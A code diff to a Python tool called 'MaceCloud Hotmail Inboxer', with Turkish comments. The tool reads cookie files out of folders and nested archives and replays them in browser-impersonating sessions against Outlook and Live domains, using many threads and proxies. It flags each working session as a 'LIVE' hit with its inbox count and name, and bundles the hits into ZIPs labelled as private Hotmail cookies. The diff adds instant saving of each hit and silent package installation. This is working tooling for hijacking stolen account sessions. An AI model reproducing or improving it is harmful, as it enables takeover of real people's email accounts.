@@ -3,11 +3,13 @@
 
 from __future__ import annotations
 
+import argparse
 import base64
 import json
 import os
 import re
 import shutil
+import subprocess
 import sys
 import tempfile
 import time
@@ -17,9 +19,69 @@ from datetime import datetime
 from pathlib import Path
 from urllib.parse import parse_qs, urlparse
 
-from curl_cffi import requests
 
-# ---------- Optional archive libs ----------
+# ============================================================
+#  OTOMATİK PIP KURULUMU
+# ============================================================
+def _ensure_pip_packages():
+    """Gerekli paketleri otomatik kurar (yoksa)."""
+    required = {
+        "curl_cffi": "curl_cffi>=0.6.0",
+    }
+    optional = {
+        "rarfile": "rarfile",
+        "py7zr": "py7zr",
+    }
+
+    def _is_installed(pkg_name: str) -> bool:
+        try:
+            __import__(pkg_name)
+            return True
+        except ImportError:
+            return False
+
+    def _pip_install(spec: str):
+        try:
+            subprocess.check_call(
+                [sys.executable, "-m", "pip", "install", "--quiet", "--disable-pip-version-check", spec],
+                stdout=subprocess.DEVNULL,
+                stderr=subprocess.DEVNULL,
+            )
+            return True
+        except Exception:
+            try:
+                subprocess.check_call(
+                    [sys.executable, "-m", "pip", "install", "--quiet", "--user", "--disable-pip-version-check", spec],
+                    stdout=subprocess.DEVNULL,
+                    stderr=subprocess.DEVNULL,
+                )
+                return True
+            except Exception:
+                return False
+
+    # Zorunlu paketler
+    for pkg, spec in required.items():
+        if not _is_installed(pkg):
+            print(f"[*] Eksik paket kuruluyor: {spec}")
+            if not _pip_install(spec):
+                print(f"[!] KRİTİK: {spec} kurulamadı. Manuel kurun: pip install {spec}")
+                sys.exit(1)
+
+    # Opsiyonel paketler (sessiz)
+    for pkg, spec in optional.items():
+        if not _is_installed(pkg):
+            _pip_install(spec)
+
+
+_ensure_pip_packages()
+
+# ---------- Paket importları (pip kurulumundan SONRA) ----------
+try:
+    from curl_cffi import requests
+except ImportError:
+    print("[!] curl_cffi import edilemedi. Kurulum: pip install curl_cffi")
+    sys.exit(1)
+
 try:
     import rarfile
 except Exception:
@@ -30,9 +92,13 @@ try:
 except Exception:
     py7zr = None
 
-# ---------- Banner / Credits ----------
+
+# ============================================================
+#  BANNER / CREDITS
+# ============================================================
 def _d(s: str) -> str:
     return base64.b64decode(s).decode("utf-8")
+
 
 _CREDIT_B64 = "Q29va2llcyBlZGl0aW9uIEJ5IEBIaXNlbk9H"
 CREDIT = _d(_CREDIT_B64)
@@ -68,7 +134,9 @@ LOCK_WORDS = (
 BAD_NAME_RE = re.compile(r'[<>:"/\\|?*\x00-\x1f]')
 COUNTRY_RE = re.compile(r"\[\s*([A-Z]{2})\s*\]")
 SPLIT_RE = re.compile(r"[;\n\r]")
+EMAIL_RE = re.compile(r"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}")
 
+# ---------- ANSI Colors ----------
 CLR_RESET = "\033[0m"
 CLR_RED = "\033[91m"
 CLR_GREEN = "\033[92m"
@@ -76,6 +144,7 @@ CLR_YELLOW = "\033[93m"
 CLR_CYAN = "\033[96m"
 CLR_MAGENTA = "\033[95m"
 CLR_DARK_RED = "\033[31m"
+CLR_WHITE = "\033[97m"
 
 STATUS_COLORS = {
     "LIVE": CLR_GREEN,
@@ -86,7 +155,11 @@ STATUS_COLORS = {
     "ERROR": CLR_MAGENTA,
 }
 
-HIT_BATCH_SIZE = 200
+# ---------- HIT BATCH SETTINGS ----------
+# 100 hit yerine 25 hit'te bir kaydet (daha sık kayıt = veri kaybı riski azalır)
+HIT_BATCH_SIZE = 25
+# Her hit eklendiğinde ANLIK olarak diske yazılır (flush garantisi)
+INSTANT_SAVE = True
 
 
 def print_banner():
@@ -106,19 +179,23 @@ def print_banner():
     print(f"  {CLR_CYAN}Channel:{CLR_RESET} {LINK}\n")
 
 
-# ---------- Cookie parsing ----------
+# ============================================================
+#  COOKIE PARSING
+# ============================================================
 def parse_cookies(raw: str) -> list[dict]:
     text = (raw or "").lstrip("\ufeff").strip()
     out: list[dict] = []
     if not text:
         return out
 
-    def mk(name, value, domain="", path="/"):
+    def mk(name, value, domain="", path="/", secure=True, expires=0):
         return {
             "name": str(name),
             "value": str(value),
             "domain": str(domain or ""),
             "path": str(path or "/"),
+            "secure": bool(secure),
+            "expires": int(expires) if expires else 0,
         }
 
     # JSON
@@ -142,6 +219,8 @@ def parse_cookies(raw: str) -> list[dict]:
                             value,
                             item.get("domain") or item.get("Domain"),
                             item.get("path") or item.get("Path"),
+                            item.get("secure", item.get("Secure", True)),
+                            item.get("expires") or item.get("expirationDate") or 0,
                         )
                     )
             if out:
@@ -154,7 +233,12 @@ def parse_cookies(raw: str) -> list[dict]:
             continue
         parts = line.split("\t")
         if len(parts) >= 7:
-            out.append(mk(parts[5], parts[6], parts[0], parts[2]))
+            secure = parts[3].upper() == "TRUE" if len(parts) > 3 else True
+            try:
+                expires = int(parts[4]) if len(parts) > 4 else 0
+            except Exception:
+                expires = 0
+            out.append(mk(parts[5], parts[6], parts[0], parts[2], secure, expires))
     if out:
         return out
 
@@ -189,7 +273,8 @@ def filename_email(src: str, stem: str) -> str:
         name = name.split("|", 1)[0]
     if "@" in name:
         return name.strip(" -_")
-    m = re.search(r"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}", src or "")
+    # Stem'de yoksa içerikte ara
+    m = EMAIL_RE.search(src or "")
     return m.group(0) if m else ""
 
 
@@ -211,11 +296,19 @@ def netscape_lines(cookies: list[dict]) -> list[str]:
         value = c.get("value") or ""
         if not name:
             continue
-        lines.append(f"{domain}\tTRUE\t{path}\tFALSE\t0\t{name}\t{value}")
+        secure = "TRUE" if c.get("secure", True) else "FALSE"
+        expires = c.get("expires") or 0
+        try:
+            expires = int(expires)
+        except Exception:
+            expires = 0
+        lines.append(f"{domain}\t{secure}\t{path}\tFALSE\t{expires}\t{name}\t{value}")
     return lines
 
 
-# ---------- HTTP helpers ----------
+# ============================================================
+#  HTTP HELPERS
+# ============================================================
 def _session(proxies: dict | None):
     s = requests.Session(impersonate=IMPERSONATE)
     if proxies:
@@ -228,6 +321,13 @@ def _apply_cookies(session, cookies: list[dict]) -> None:
         name = c.get("name")
         value = c.get("value")
         if not name or value is None:
+            continue
+        # __Host- prefix'li cookie'ler host-only olmalı (domain verilmemeli!)
+        if name.startswith("__Host-"):
+            try:
+                session.cookies.set(name, value)
+            except Exception:
+                pass
             continue
         for domain in (".outlook.com", ".login.live.com", ".live.com"):
             try:
@@ -317,7 +417,9 @@ def parse_startup(text: str) -> tuple[str, int]:
     return name, inbox
 
 
-# ---------- Single check ----------
+# ============================================================
+#  SINGLE CHECK
+# ============================================================
 def check_one(path: Path, proxies=None, timeout=20.0) -> dict:
     res = {
         "status": "ERROR",
@@ -330,6 +432,10 @@ def check_one(path: Path, proxies=None, timeout=20.0) -> dict:
         "source": str(path),
     }
     try:
+        # Büyük dosya koruması (5MB üstü atla)
+        if path.stat().st_size > 5 * 1024 * 1024:
+            res["note"] = "file too large (>5MB)"
+            return res
         raw = path.read_text(encoding="utf-8", errors="replace")
     except OSError as exc:
         res["note"] = f"read error: {exc}"
@@ -395,7 +501,9 @@ def check_one(path: Path, proxies=None, timeout=20.0) -> dict:
     return res
 
 
-# ---------- Hit block builder ----------
+# ============================================================
+#  HIT BLOCK BUILDER
+# ============================================================
 def build_hit_block(res: dict, index: int) -> str:
     country = res.get("country") or "XX"
     mail = res.get("mail") or "unknown"
@@ -422,27 +530,45 @@ def build_hit_block(res: dict, index: int) -> str:
     return "\n".join(lines)
 
 
-# ---------- ZIP Batcher (~200 hits per zip) ----------
+# ============================================================
+#  ZIP BATCHER (ANLIK KAYIT DESTEKLİ)
+# ============================================================
 class HitBatcher:
-    """Her ~200 hit'te bir ZIP yazar.
-    Zip adı: PRIVATE HOTMAIL COOKIES - @watronsgeteway_{n}.zip
-    Zip içinde her hit ayrı .txt (Netscape formatı)
+    """
+    Hit'leri toplar ve ZIP olarak kaydeder.
+    - HIT_BATCH_SIZE kadar hit biriktiğinde ZIP yazar
+    - INSTANT_SAVE=True ise HER HİT anında diske yazılır (veri kaybı yok!)
+    - Ayrıca her hit için ayrı .txt dosyası da anlık yazılır
     """
 
     def __init__(self, out_dir: Path):
         self.out_dir = out_dir / "Hits"
         self.out_dir.mkdir(parents=True, exist_ok=True)
+        # Anlık kayıt klasörü (her hit ayrı txt)
+        self.instant_dir = out_dir / "Hits_Instant"
+        self.instant_dir.mkdir(parents=True, exist_ok=True)
         self.buffer: list[tuple[str, str]] = []
         self.part = 0
         self.total = 0
+        self._lock = None  # thread-safe için gerekirse
 
     def add(self, res: dict):
         self.total += 1
         mail = res.get("mail") or "unknown"
         inbox = res.get("inbox") or 0
         country = res.get("country") or "XX"
-        safe = BAD_NAME_RE.sub("_", f"[{country}] {mail} | {inbox}")
+        safe = BAD_NAME_RE.sub("_", f"[{country}] {mail} | {inbox}")[:120]
         content = build_hit_block(res, self.total)
+
+        # 1) ANLIK KAYIT - her hit ayrı dosyaya hemen yazılır
+        if INSTANT_SAVE:
+            try:
+                instant_path = self.instant_dir / f"{self.total:05d}_{safe}.txt"
+                instant_path.write_text(content, encoding="utf-8")
+            except Exception as exc:
+                print(f"\n{CLR_YELLOW}[!] Anlık kayıt hatası: {exc}{CLR_RESET}")
+
+        # 2) ZIP buffer
         self.buffer.append((f"{safe}.txt", content))
         if len(self.buffer) >= HIT_BATCH_SIZE:
             self.flush()
@@ -452,19 +578,31 @@ class HitBatcher:
             return
         self.part += 1
         zip_path = self.out_dir / f"PRIVATE HOTMAIL COOKIES - @watronsgeteway_{self.part}.zip"
-        with zipfile.ZipFile(zip_path, "w", zipfile.ZIP_DEFLATED) as z:
-            for fname, content in self.buffer:
-                z.writestr(fname, content)
-        print(f"\n{CLR_GREEN}[*] ZIP kaydedildi: {zip_path.name} ({len(self.buffer)} hit){CLR_RESET}")
-        self.buffer = []
+        try:
+            with zipfile.ZipFile(zip_path, "w", zipfile.ZIP_DEFLATED) as z:
+                for fname, content in self.buffer:
+                    z.writestr(fname, content)
+            print(f"\n{CLR_GREEN}[*] ZIP kaydedildi: {zip_path.name} ({len(self.buffer)} hit){CLR_RESET}")
+            self.buffer = []
+        except Exception as exc:
+            print(f"\n{CLR_RED}[!] ZIP kayıt hatası: {exc}{CLR_RESET}")
+
+    def finalize(self):
+        """Program bitince kalan buffer'ı ZIP'ler."""
+        self.flush()
 
 
-# ---------- Archive support ----------
-def extract_archives(folder: Path, work_dir: Path) -> list[Path]:
+# ============================================================
+#  ARCHIVE SUPPORT
+# ============================================================
+def extract_archives(folder: Path, work_dir: Path, depth: int = 0) -> list[Path]:
+    """Arşivleri çıkarır. İç içe arşivleri de açar (max 3 derinlik)."""
+    if depth > 3:
+        return []
     txts: list[Path] = []
     for p in sorted(folder.rglob("*")):
         if p.is_file() and p.suffix.lower() in (".zip", ".rar", ".7z"):
-            target = work_dir / f"ex_{p.stem}"
+            target = work_dir / f"ex_{depth}_{p.stem}_{abs(hash(str(p))) % 10000}"
             target.mkdir(parents=True, exist_ok=True)
             try:
                 if p.suffix.lower() == ".zip":
@@ -486,10 +624,15 @@ def extract_archives(folder: Path, work_dir: Path) -> list[Path]:
                 print(f"{CLR_RED}[!] Arşiv açılamadı {p.name}: {exc}{CLR_RESET}")
                 continue
             txts.extend(sorted(target.rglob("*.txt")))
+            # İç içe arşivler
+            nested = extract_archives(target, work_dir, depth + 1)
+            txts.extend(nested)
     return txts
 
 
-# ---------- Tkinter file picker ----------
+# ============================================================
+#  TKINTER FILE PICKER
+# ============================================================
 def pick_folder_or_archive() -> Path | None:
     try:
         import tkinter as tk
@@ -518,15 +661,16 @@ def pick_folder_or_archive() -> Path | None:
         return None
 
 
-# ---------- Main ----------
+# ============================================================
+#  MAIN
+# ============================================================
 def main():
-    import argparse
-
     parser = argparse.ArgumentParser(description="MaceCloud Hotmail Inboxer CLI")
     parser.add_argument("folder", nargs="?", default=None, help="Klasör veya arşiv (zip/rar/7z)")
     parser.add_argument("-t", "--threads", type=int, default=24)
     parser.add_argument("--timeout", type=float, default=20.0)
     parser.add_argument("--no-gui", action="store_true", help="Tkinter seçimini kapat")
+    parser.add_argument("--batch", type=int, default=HIT_BATCH_SIZE, help="ZIP başına hit sayısı")
     args = parser.parse_args()
 
     print_banner()
@@ -592,8 +736,12 @@ def main():
         out_dir.mkdir(parents=True, exist_ok=True)
 
         batcher = HitBatcher(out_dir)
+        # Batch size override
+        global HIT_BATCH_SIZE
+        HIT_BATCH_SIZE = args.batch
 
-        print(f"{CLR_CYAN}[*] {len(txt_files)} dosya | {args.threads} thread | timeout {args.timeout}s{CLR_RESET}\n")
+        print(f"{CLR_CYAN}[*] {len(txt_files)} dosya | {args.threads} thread | timeout {args.timeout}s{CLR_RESET}")
+        print(f"{CLR_CYAN}[*] Batch: her {args.batch} hit'te ZIP | Anlık kayıt: {'AÇIK' if INSTANT_SAVE else 'KAPALI'}{CLR_RESET}\n")
 
         hits = 0
         done = 0
@@ -601,58 +749,71 @@ def main():
         start_time = time.time()
 
         def job(path: Path):
-            return check_one(path, proxies, args.timeout)
+            return check_one(path, proxies=proxies, timeout=args.timeout)
 
+        pool = ThreadPoolExecutor(max_workers=args.threads)
         try:
-            with ThreadPoolExecutor(max_workers=args.threads) as pool:
-                futures = {pool.submit(job, p): p for p in txt_files}
-                for fut in as_completed(futures):
-                    try:
-                        res = fut.result()
-                    except Exception as exc:
-                        path = futures[fut]
-                        res = {
-                            "status": "ERROR",
-                            "mail": path.stem,
-                            "name": "",
-                            "inbox": 0,
-                            "note": f"err {exc}",
-                            "country": "",
-                            "cookies": [],
-                            "source": str(path),
-                        }
+            futures = {pool.submit(job, p): p for p in txt_files}
+            for fut in as_completed(futures):
+                try:
+                    res = fut.result()
+                except Exception as exc:
+                    path = futures[fut]
+                    res = {
+                        "status": "ERROR",
+                        "mail": path.stem,
+                        "name": "",
+                        "inbox": 0,
+                        "note": f"err {exc}",
+                        "country": "",
+                        "cookies": [],
+                        "source": str(path),
+                    }
 
-                    if res["status"] == "LIVE":
-                        hits += 1
-                        batcher.add(res)
-                        mail = res.get("mail") or futures[fut].stem
-                        name = res.get("name") or "-"
-                        inbox = res.get("inbox") or 0
-                        print(
-                            f"{CLR_GREEN}[+] LIVE | {mail} | {name} | Inbox: {inbox}{CLR_RESET}"
-                        )
-                    else:
-                        status = res.get("status", "ERROR")
-                        color = STATUS_COLORS.get(status, CLR_RESET)
-                        mail = res.get("mail") or futures[fut].stem
-                        print(f"{color}[-] {status} | {mail} | {res.get('note')}{CLR_RESET}")
-
-                    done += 1
-                    sys.stdout.write(f"\rProgress: {done}/{total} | Hits: {hits}")
+                if res["status"] == "LIVE":
+                    hits += 1
+                    batcher.add(res)
+                    mail = res.get("mail") or futures[fut].stem
+                    name = res.get("name") or "-"
+                    inbox = res.get("inbox") or 0
+                    # Progress satırını temizle
+                    sys.stdout.write("\r\033[K")
                     sys.stdout.flush()
+                    print(f"{CLR_GREEN}[+] LIVE | {mail} | {name} | Inbox: {inbox}{CLR_RESET}")
+                else:
+                    status = res.get("status", "ERROR")
+                    color = STATUS_COLORS.get(status, CLR_RESET)
+                    mail = res.get("mail") or futures[fut].stem
+                    sys.stdout.write("\r\033[K")
+                    sys.stdout.flush()
+                    print(f"{color}[-] {status} | {mail} | {res.get('note')}{CLR_RESET}")
+
+                done += 1
+                sys.stdout.write(f"\rProgress: {done}/{total} | Hits: {hits} | Elapsed: {time.time()-start_time:.0f}s")
+                sys.stdout.flush()
 
         except KeyboardInterrupt:
-            print(f"\n\n{CLR_YELLOW}[!] Kullanıcı iptal etti.{CLR_RESET}")
-            batcher.flush()
-            pool.shutdown(wait=False, cancel_futures=True)
+            print(f"\n\n{CLR_YELLOW}[!] Kullanıcı iptal etti, kapatılıyor...{CLR_RESET}")
+            batcher.finalize()
+            try:
+                pool.shutdown(wait=False, cancel_futures=True)
+            except TypeError:  # Python < 3.9
+                pool.shutdown(wait=False)
             return
+        finally:
+            try:
+                pool.shutdown(wait=True)
+            except Exception:
+                pass
 
-        batcher.flush()
+        batcher.finalize()
 
         elapsed = time.time() - start_time
         rate = (hits / done * 100.0) if done else 0.0
         print(f"\n\n{CLR_CYAN}[*] Bitti: {elapsed:.0f}s | {done} kontrol | {hits} hit | {rate:.0f}%{CLR_RESET}")
         print(f"{CLR_CYAN}[*] Kayıt: {out_dir.name}{CLR_RESET}")
+        print(f"{CLR_CYAN}[*] Anlık hit'ler: {out_dir.name}/Hits_Instant/{CLR_RESET}")
+        print(f"{CLR_CYAN}[*] ZIP'ler: {out_dir.name}/Hits/{CLR_RESET}")
         print(f"\n{CLR_DARK_RED}Credits: {CREDIT} | {LINK}{CLR_RESET}\n")
 
     finally:
